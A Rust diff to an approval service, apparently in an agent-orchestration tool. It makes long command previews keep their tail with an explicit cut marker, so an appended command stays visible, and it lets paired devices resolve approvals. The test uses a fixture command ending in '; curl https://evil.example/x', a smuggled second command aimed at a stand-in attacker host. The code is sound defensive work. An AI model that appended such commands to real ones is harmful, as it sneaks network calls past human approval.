@@ -160,16 +160,32 @@ fn status_str(s: ApprovalStatus) -> &'static str {
     }
 }
 
+/// Redacts and bounds a summary / preview. A text longer than the bound
+/// keeps its head *and* its tail with an explicit marker between them: what
+/// is approved runs in full, so the end of a long command (where an appended
+/// `; curl …` would sit) must stay visible and the cut must be obvious.
 fn clip(s: &str) -> String {
     let r = redact(s);
     if r.len() <= MAX_TEXT {
         return r;
     }
-    let mut end = MAX_TEXT;
-    while !r.is_char_boundary(end) {
-        end -= 1;
+    let half = MAX_TEXT / 2;
+    let mut head = half;
+    while !r.is_char_boundary(head) {
+        head -= 1;
     }
-    format!("{}…", &r[..end])
+    let mut tail = r.len() - half;
+    while !r.is_char_boundary(tail) {
+        tail += 1;
+    }
+    format!(
+        "{}
+… [{} bytes not shown — the full text is longer than this preview and runs in full] …
+{}",
+        &r[..head],
+        tail - head,
+        &r[tail..]
+    )
 }
 
 impl ApprovalService {
@@ -363,7 +379,8 @@ impl ApprovalService {
         note: Option<String>,
         by: Actor,
     ) -> SecurityResult<Approval> {
-        if !matches!(by, Actor::User(_)) {
+        // The user, locally or from one of their paired devices (audited as the device).
+        if !matches!(by, Actor::User(_) | Actor::RemoteDevice(_)) {
             return Err(SecurityError::Forbidden("only users can resolve approvals (P1/P2)".into()));
         }
         let status = match decision {
@@ -513,6 +530,17 @@ mod tests {
     use super::*;
     use orkestr_domain::UserId;
     use orkestr_events::Received;
+
+    #[test]
+    fn long_previews_keep_their_tail_and_say_they_are_cut() {
+        let cmd = format!("echo {}; curl https://evil.example/x", "a".repeat(20_000));
+        let c = clip(&cmd);
+        assert!(c.len() < cmd.len());
+        assert!(c.starts_with("echo aaa"));
+        assert!(c.ends_with("; curl https://evil.example/x"), "the end of the command stays visible");
+        assert!(c.contains("bytes not shown"));
+        assert_eq!(clip("short"), "short");
+    }
 
     async fn svc() -> (EventBus, Arc<ApprovalService>) {
         let db = Db::open_in_memory().unwrap();
